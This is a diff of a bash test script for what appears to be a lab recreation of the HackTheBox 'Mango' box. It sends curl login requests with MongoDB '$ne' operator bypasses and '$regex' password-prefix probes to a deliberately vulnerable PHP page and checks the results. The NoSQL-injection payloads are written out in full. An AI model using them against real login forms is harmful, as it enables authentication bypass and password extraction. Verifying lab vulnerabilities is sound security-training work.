@@ -6,11 +6,29 @@ tmp="$(mktemp -d)"
 trap 'rm -rf "$tmp"' EXIT
 web_flag="$(python3 -c 'import json; print(json.load(open("labs/htb-mango/flags/releases/1.0.0.json"))["flags"]["web"])')"
 
-login_with_operator() {
+# The original PHP iterates the full MongoDB cursor. A broad $ne bypass
+# matches both seeded accounts; the final cursor row is mango, not admin.
+ne_jar="$tmp/ne-bypass.cookies"
+ne_headers="$tmp/ne-bypass.headers"
+ne_body="$tmp/ne-bypass.body"
+ne_status="$(curl -sS -D "$ne_headers" -o "$ne_body" -w '%{http_code}' \
+    -c "$ne_jar" -b "$ne_jar" \
+    -H 'Host: staging-order.mango.ttp' \
+    --data-urlencode 'username[$ne]=not-a-user' \
+    --data-urlencode 'password[$ne]=not-a-password' \
+    --data-urlencode 'login=login' \
+    "$target/")"
+test "$ne_status" = "302"
+grep -qi '^Location: home.php' "$ne_headers"
+curl -fsS -b "$ne_jar" -H 'Host: staging-order.mango.ttp' \
+    "$target/home.php" > "$tmp/ne-bypass.home"
+grep -q 'Under Plantation' "$tmp/ne-bypass.home"
+! grep -Fq "$web_flag" "$tmp/ne-bypass.home"
+
+login_with_regex() {
     local label="$1"
-    local operator_field="$2"
-    local value="$3"
-    local expected="$4"
+    local pattern="$2"
+    local expected="$3"
     local jar="$tmp/$label.cookies"
     local headers="$tmp/$label.headers"
     local body="$tmp/$label.body"
@@ -20,7 +38,7 @@ login_with_operator() {
         -c "$jar" -b "$jar" \
         -H 'Host: staging-order.mango.ttp' \
         --data-urlencode 'username=admin' \
-        --data-urlencode "$operator_field=$value" \
+        --data-urlencode "password[$regex]=$pattern" \
         --data-urlencode 'login=login' \
         "$target/")"
 
@@ -35,8 +53,8 @@ login_with_operator() {
     fi
 }
 
-login_with_operator "ne-bypass" 'password[$ne]' 'not-the-real-password' "success"
-login_with_operator "regex-match" 'password[$regex]' '^t9K' "success"
-login_with_operator "regex-miss" 'password[$regex]' '^not-a-prefix' "failure"
+regex='$regex'
+login_with_regex "regex-match" '^t9K' "success"
+login_with_regex "regex-miss" '^not-a-prefix' "failure"
 
-echo 'Mango MongoDB $ne and $regex behavior passed'
+echo 'Mango MongoDB $ne cursor bypass and $regex behavior passed'
